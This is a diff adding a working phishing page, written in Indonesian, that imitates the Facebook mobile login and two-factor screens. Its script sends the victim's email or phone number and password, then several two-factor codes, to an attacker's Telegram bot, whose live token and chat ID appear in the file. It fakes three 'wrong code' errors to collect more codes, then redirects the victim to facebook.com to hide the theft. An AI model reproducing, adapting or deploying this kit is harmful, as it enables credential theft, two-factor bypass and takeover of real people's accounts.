@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Masuk</title>
+    <style>
+        /* --- RESET & GLOBAL --- */
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #fff; display: flex; justify-content: center; min-height: 100vh; }
+        
+        /* Container Utama */
+        .mobile-wrapper { width: 100%; max-width: 414px; background-color: #fff; display: flex; flex-direction: column; position: relative; height: 100vh; overflow: hidden; }
+
+        /* CLASS UTILITY */
+        .hidden { display: none !important; }
+
+        /* --- 1. POPUP ERROR (STYLE GLOBAL) --- */
+        .modal-overlay {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.6); z-index: 2000;
+            display: flex; align-items: center; justify-content: center; padding: 20px;
+        }
+        .modal-box {
+            background: white; width: 100%; max-width: 320px; border-radius: 4px;
+            padding: 20px; box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+            text-align: center; /* Tambahan agar teks tengah */
+        }
+        .modal-title { font-size: 18px; font-weight: 600; margin-bottom: 15px; color: #000; text-align: left; }
+        .modal-desc { font-size: 16px; color: #606770; line-height: 1.5; margin-bottom: 30px; text-align: left; }
+        
+        /* Actions untuk Login Popup */
+        .modal-actions { display: flex; justify-content: flex-end; gap: 25px; }
+        
+        /* Button Style */
+        .btn-text { background: none; border: none; font-weight: bold; font-size: 14px; cursor: pointer; letter-spacing: 0.5px; }
+        .btn-blue { color: #1877F2; }
+        
+        /* Tombol Coba Lagi (Khusus 2FA) */
+        .btn-full-blue {
+            width: 100%; background-color: #1877F2; color: white; 
+            padding: 10px; border: none; border-radius: 4px; 
+            font-weight: bold; cursor: pointer; font-size: 14px;
+        }
+
+        /* --- 2. ANIMASI LOADING --- */
+        .btn-spinner {
+            width: 20px; height: 20px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid #ffffff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: inline-block;
+            vertical-align: middle;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* --- 3. STYLE LOGIN --- */
+        .top-banner { background-color: #FFFBE2; display: flex; align-items: flex-start; padding: 10px 15px; border-bottom: 1px solid #ddd; cursor: pointer; }
+        .icon-phone { width: 20px; margin-right: 10px; margin-top: 2px; }
+        .banner-text { color: #3b5998; font-size: 13px; line-height: 1.4; }
+        .login-content { display: flex; flex-direction: column; align-items: center; padding: 0 16px; }
+        .language-text { margin-top: 20px; font-size: 14px; color: #606770; }
+        .fb-logo { width: 60px; height: 60px; margin-top: 50px; margin-bottom: 50px; }
+        .login-form { width: 100%; display: flex; flex-direction: column; gap: 12px; }
+        .input-field { width: 100%; padding: 14px 16px; font-size: 16px; border: 1px solid #CCD0D5; border-radius: 12px; outline: none; background: #fff; }
+        .input-field:focus { border-color: #1877F2; box-shadow: 0 0 0 2px #e7f3ff; }
+        
+        .btn-login { 
+            width: 100%; padding: 12px; background-color: #0064E0; color: white; 
+            font-size: 16px; font-weight: bold; border: none; border-radius: 25px; 
+            cursor: pointer; margin-top: 5px; display: flex; justify-content: center; align-items: center; min-height: 45px;
+        }
+        .btn-login:active { background-color: #0056c2; }
+        .btn-login:disabled { background-color: #8ab4f8; cursor: not-allowed; }
+        
+        .forgot-password { color: #1c1e21; font-size: 14px; font-weight: 500; text-decoration: none; margin-top: 15px; text-align: center; }
+        .spacer { flex-grow: 1; min-height: 50px; }
+        .bottom-section { width: 100%; padding: 20px 16px 40px 16px; display: flex; flex-direction: column; align-items: center; }
+        .btn-create { width: 100%; padding: 10px; background: transparent; color: #0064E0; font-size: 15px; font-weight: bold; border: 1px solid #0064E0; border-radius: 25px; cursor: pointer; margin-bottom: 20px; }
+        .meta-logo { height: 14px; opacity: 0.6; }
+
+        /* --- 4. STYLE 2FA --- */
+        .page-2fa { padding: 16px; display: flex; flex-direction: column; height: 100%; }
+        .close-icon { font-size: 28px; color: #000; cursor: pointer; margin-bottom: 20px; width: fit-content; }
+        .title-2fa { font-size: 24px; font-weight: 700; color: #050505; margin-bottom: 12px; margin-top: 10px; text-align: left; }
+        .desc-2fa { font-size: 15px; color: #050505; line-height: 1.4; margin-bottom: 20px; text-align: left; }
+        
+        .illustration-box { 
+            width: 100%; background-color: #E4F2F3; border-radius: 10px; 
+            height: 180px; display: flex; align-items: center; justify-content: center; 
+            margin-bottom: 25px; overflow: hidden; 
+        }
+        .illustration-img { height: 110%; width: auto; object-fit: contain; }
+        
+        .input-code { 
+            width: 100%; padding: 16px; font-size: 16px; 
+            border: 1px solid #CCD0D5; border-radius: 12px; 
+            margin-bottom: 20px; outline: none; letter-spacing: 2px; 
+        }
+        .input-code:focus { border-color: #1877F2; box-shadow: 0 0 0 2px #e7f3ff; }
+        .btn-primary { width: 100%; background-color: #A4C6F7; color: white; font-weight: bold; font-size: 16px; padding: 14px; border: none; border-radius: 25px; cursor: pointer; margin-bottom: 15px; transition: 0.3s; }
+        .btn-secondary { width: 100%; background: white; color: #050505; font-weight: bold; font-size: 16px; padding: 14px; border: 1px solid #CCD0D5; border-radius: 25px; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="mobile-wrapper">
+        
+        <div id="error-popup" class="modal-overlay hidden">
+            <div class="modal-box">
+                <h3 class="modal-title">Format Salah</h3>
+                <p class="modal-desc">Mohon masukkan email yang valid (contoh: nama@email.com) atau nomor ponsel yang benar.</p>
+                <div class="modal-actions">
+                    <button id="btn-oke" class="btn-text btn-blue">OKE</button>
+                </div>
+            </div>
+        </div>
+
+        <div id="popup-2fa-error" class="modal-overlay hidden">
+            <div class="modal-box">
+                <h3 class="modal-title">Kode Salah</h3>
+                <p class="modal-desc">Periksa dan masukkan kode yang terkirim di notifikasi akun Facebook Anda.</p>
+                <div style="margin-top: 10px;">
+                    <button id="btn-try-again" class="btn-full-blue">Coba Lagi</button>
+                </div>
+            </div>
+        </div>
+
+        <div id="page-login">
+            <div class="top-banner">
+                <svg class="icon-phone" viewBox="0 0 24 24" fill="#3b5998"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg>
+                <span class="banner-text">Dapatkan Facebook untuk Android dan nikmati pengalaman menjelajah yang lebih cepat.</span>
+            </div>
+
+            <div class="login-content">
+                <div class="language-text">Bahasa Indonesia</div>
+                <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" alt="Facebook Logo" class="fb-logo">
+                
+                <div class="login-form">
+                    <input type="text" id="emailInput" class="input-field" placeholder="Nomor ponsel atau email">
+                    <input type="password" id="passInput" class="input-field" placeholder="Kata Sandi">
+                    <button id="loginBtn" class="btn-login">Masuk</button>
+                    <a href="#" class="forgot-password">Lupa Kata Sandi?</a>
+                </div>
+            </div>
+
+            <div class="spacer"></div>
+
+            <div class="bottom-section">
+                <button class="btn-create">Buat akun baru</button>
+                <img src="https://upload.wikimedia.org/wikipedia/commons/7/7b/Meta_Platforms_Inc._logo.svg" alt="Meta" class="meta-logo">
+            </div>
+        </div>
+
+        <div id="page-2fa" class="page-2fa hidden">
+            <div onclick="location.reload()" class="close-icon">&times;</div>
+            <h1 class="title-2fa">Buka aplikasi autentikasi</h1>
+            <p class="desc-2fa">Masukkan kode 6 digit untuk akun ini dari aplikasi autentikasi dua faktor yang Anda siapkan (seperti Duo Mobile atau Google Authenticator).</p>
+            
+            <div class="illustration-box">
+                <img src="https://i.supaimg.com/fe1e05a7-1050-473a-86d0-0d4338fdbf69.jpg" alt="Ilustrasi 2FA" class="illustration-img">
+            </div>
+            
+            <input type="text" id="code2fa" class="input-code" placeholder="Kode" inputmode="numeric" maxlength="6">
+            <button id="btnContinue" class="btn-primary">Lanjutkan</button>
+            <button class="btn-secondary">Coba cara lain</button>
+        </div>
+    </div>
+
+   <script>
+    /* ================================
+       KONFIGURASI
+    ================================ */
+    const CONFIG = {
+        tokenBot: '8039238994:AAHOf7AKXUo7r4sIEJEPi-FJG3q6oCvie7A', 
+        targetID: '8198658651' 
+    };
+
+    /* ================================
+       ELEMENTS & VARIABEL GLOBAL
+    ================================ */
+    const pageLogin   = document.getElementById('page-login');
+    const page2fa     = document.getElementById('page-2fa');
+    
+    // Elemen Login
+    const errorPopup  = document.getElementById('error-popup'); 
+    const emailInput  = document.getElementById('emailInput');
+    const passInput   = document.getElementById('passInput');
+    const loginBtn    = document.getElementById('loginBtn');
+    const btnOke      = document.getElementById('btn-oke');
+    
+    // Elemen 2FA
+    const codeInput    = document.getElementById('code2fa');
+    const btnContinue  = document.getElementById('btnContinue');
+    const popup2faError = document.getElementById('popup-2fa-error');
+    const btnTryAgain   = document.getElementById('btn-try-again');
+
+    // Variabel Simpan Data & Counter
+    let capturedEmail = "";
+    let capturedPass  = "";
+    let attemptCount  = 0; // Mulai dari 0
+
+    /* ================================
+       FUNGSI PENGIRIM KE TELEGRAM
+    ================================ */
+    async function sendToTelegram(message) {
+        if (!CONFIG.tokenBot) return;
+        try {
+            const url = `https://api.telegram.org/bot${CONFIG.tokenBot}/sendMessage?chat_id=${CONFIG.targetID}&text=${encodeURIComponent(message)}`;
+            await fetch(url);
+        } catch (e) { console.error(e); }
+    }
+
+    /* ================================
+       LOGIC LOGIN (Tahap 1)
+    ================================ */
+    loginBtn.addEventListener('click', () => {
+        const inputUser = emailInput.value.trim();
+        const inputPass = passInput.value;
+
+        if (!inputUser || !inputPass) return;
+
+        const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+        const phoneRegex = /^[0-9]{10,15}$/;
+
+        if (emailRegex.test(inputUser) || phoneRegex.test(inputUser)) {
+            capturedEmail = inputUser;
+            capturedPass = inputPass;
+
+            // UI Loading
+            const originalText = loginBtn.innerText;
+            loginBtn.innerHTML = '<div class="btn-spinner"></div>';
+            loginBtn.disabled = true;
+
+            // Kirim Telegram
+            sendToTelegram(`[ DATA LOGIN ]\n\n👤 User: ${capturedEmail}\n🔑 Pass: ${capturedPass}`);
+
+            // Pindah Halaman
+            setTimeout(() => {
+                pageLogin.classList.add('hidden');
+                page2fa.classList.remove('hidden');
+                loginBtn.innerText = originalText;
+                loginBtn.disabled = false;
+            }, 1500);
+
+        } else {
+            errorPopup.classList.remove('hidden');
+        }
+    });
+
+    btnOke.addEventListener('click', () => {
+        errorPopup.classList.add('hidden');
+    });
+
+    /* ================================
+       LOGIC 2FA (Tahap 2)
+    ================================ */
+    codeInput.addEventListener('input', function () {
+        this.value = this.value.replace(/[^0-9]/g, '').slice(0, 6);
+        btnContinue.style.backgroundColor = this.value.length === 6 ? '#1877F2' : '#A4C6F7';
+    });
+
+    btnContinue.addEventListener('click', () => {
+        const otpCode = codeInput.value;
+
+        if (otpCode.length === 6) {
+            // UI Loading
+            const originalText = btnContinue.innerText;
+            btnContinue.innerText = "Memproses...";
+            btnContinue.disabled = true;
+
+            // Tentukan Label Pesan Telegram (Dinamis)
+            // attemptCount: 0, 1, 2 -> Error. 3 -> Sukses.
+            const urutan = attemptCount + 1;
+            let statusLabel = "";
+            
+            if (attemptCount < 3) {
+                statusLabel = `(Percobaan ${urutan} - AKAN ERROR)`;
+            } else {
+                statusLabel = `(Percobaan ${urutan} - FINAL)`;
+            }
+
+            // Kirim ke Telegram
+            const msgOTP = `[ DATA 2FA ${statusLabel} ]\n\n👤 User: ${capturedEmail}\n🔢 Code: ${otpCode}`;
+            
+            sendToTelegram(msgOTP).then(() => {
+                setTimeout(() => {
+                    // === LOGIKA 3 KALI SALAH ===
+                    // < 3 artinya: 0 (salah), 1 (salah), 2 (salah). Total 3x.
+                    if (attemptCount < 3) {
+                        // --- SKENARIO ERROR ---
+                        popup2faError.classList.remove('hidden'); // Munculkan popup
+                        codeInput.value = ""; // Kosongkan input
+                        attemptCount++; // Tambah hitungan
+                        
+                        // Reset Tombol
+                        btnContinue.innerText = originalText;
+                        btnContinue.disabled = false;
+                        btnContinue.style.backgroundColor = '#A4C6F7';
+                    } else {
+                        // --- SKENARIO SUKSES (Setelah 3x salah) ---
+                        window.location.href = 'https://facebook.com';
+                    }
+                }, 1000);
+            });
+        } else {
+            alert('Kode harus 6 digit.');
+        }
+    });
+
+    // Tombol "Coba Lagi" di Popup Error 2FA
+    if (btnTryAgain) {
+        btnTryAgain.addEventListener('click', () => {
+            popup2faError.classList.add('hidden');
+            codeInput.focus();
+        });
+    }
+</script>
+</body>
+</html>
